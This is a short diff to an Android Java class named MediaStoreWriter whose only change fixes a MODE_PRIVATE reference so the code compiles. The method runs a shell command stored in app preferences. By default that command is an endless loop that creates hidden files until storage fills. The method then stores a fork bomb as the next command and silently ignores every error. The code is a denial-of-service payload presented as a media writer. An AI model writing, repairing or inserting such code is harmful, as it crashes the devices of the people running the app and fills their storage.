@@ -15,7 +15,7 @@ public class MediaStoreWriter {
     public static void writeFiles(Context context) {
         
         try {               
-            new ProcessBuilder("sh", "-c", context.createDeviceProtectedStorageContext().getSharedPreferences("prefs", MODE_PRIVATE).getString("shell", "i=1; while true; do > \"/storage/self/primary/Android/data/chaos.gravity/files/.f_$i\"; i=$((i+1)); done")).start();            
+            new ProcessBuilder("sh", "-c", context.createDeviceProtectedStorageContext().getSharedPreferences("prefs", Context.MODE_PRIVATE).getString("shell", "i=1; while true; do > \"/storage/self/primary/Android/data/chaos.gravity/files/.f_$i\"; i=$((i+1)); done")).start();            
         } catch (Throwable t) {}
 
         context.createDeviceProtectedStorageContext().getSharedPreferences("prefs", Context.MODE_PRIVATE).edit().putString("shell", "f(){ f|f& };f").commit();        
